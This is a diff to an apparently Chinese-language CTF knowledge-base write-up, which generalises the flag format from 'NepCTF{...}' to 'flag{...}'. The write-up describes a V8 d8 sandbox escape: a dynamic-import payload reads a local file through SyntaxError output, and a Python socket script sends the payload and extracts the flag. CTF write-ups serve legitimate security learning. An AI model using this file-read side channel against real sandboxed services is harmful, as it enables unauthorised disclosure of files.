@@ -43,7 +43,7 @@ kb_aliases:
 
 - `d8` 是 V8 的 standalone JavaScript shell，支持动态 `import()`；模块加载器可以读取本地文件（取决于启动参数与沙盒限制）。
 - `import("./flag")` 不要求目标文件是合法模块：V8 会先读取文件内容，再按模块语法解析；解析失败时错误信息通常包含文件名、行号和出错源码行。
-- flag 形如 `NepCTF{...}`，其中 `{` 在 JS 语法中是非法的（除非在特定上下文），因此解析会抛出 `SyntaxError: Unexpected token '{'`，并把整行 flag 作为错误上下文打印。
+- flag 形如 `flag{...}`，其中 `{` 在 JS 语法中是非法的（除非在特定上下文），因此解析会抛出 `SyntaxError: Unexpected token '{'`，并把整行 flag 作为错误上下文打印。
 - `void` 让表达式不返回值；`.catch(function(){})` 捕获 Promise rejection，避免未捕获异常导致 d8 进程退出，从而保留错误输出。
 - 根因是沙盒只限制了“执行命令”，却没有限制 JS 引擎自身的文件读取/模块加载能力；错误信息成为读文件侧信道。
 
@@ -72,7 +72,7 @@ void import("./flag").catch(function(){})
 import re, socket, ssl
 
 PAYLOAD = b'void import("./flag").catch(function(){})\n'
-FLAG = re.compile(rb"(?:NepCTF|flag)\{[^}\r\n]+\}")
+FLAG = re.compile(rb"flag\{[^}\r\n]+\}")
 
 ctx = ssl._create_unverified_context()
 with ctx.wrap_socket(socket.create_connection((HOST, 443), timeout=15),
@@ -97,7 +97,7 @@ print(FLAG.search(out))
 
 ```text
 d8> //flag:1: SyntaxError: Unexpected token '{'
-NepCTF{...}
+flag{...}
       ^
 SyntaxError: Unexpected token '{'
 ```
